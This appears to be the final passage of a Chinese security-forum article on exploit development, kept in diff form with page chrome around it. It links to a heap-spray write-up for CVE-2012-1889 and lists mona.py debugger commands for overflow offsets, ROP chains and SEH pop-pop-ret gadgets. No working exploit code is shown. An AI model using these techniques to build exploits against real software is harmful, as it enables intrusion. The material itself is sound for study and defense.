+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.greyhathacker.net%2F" target="_blank">http://www.greyhathacker.net/</a><br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.programlife.net%2Fheapspray-cve2012-1889-exploit-3.html" target="_blank">http://www.programlife.net/heapspray-cve2012-1889-exploit-3.html</a><br>
+<br>
+0xCC<br>
+<br>
+指令<br>
+<br>
+!mona pattern_create 10000<br>
+<br>
+!mona findmsp<br>
+<br>
+!mona suggest<br>
+<br>
+!mona rop<br>
+<br>
+寻找rop链<br>
+<br>
+!mona she<br>
+<br>
+She 中的 pop pop ret<br>
+<br>
+<br>
+<br>
+以后大家可以去exploit-db上找一些漏洞调试来不断自我学习</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Reverse-articles.html">逆向破解</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/55/20_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5520.html"><span>anlfi</span></a><span class="posts">56篇文章</span><span class="posts">3702篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
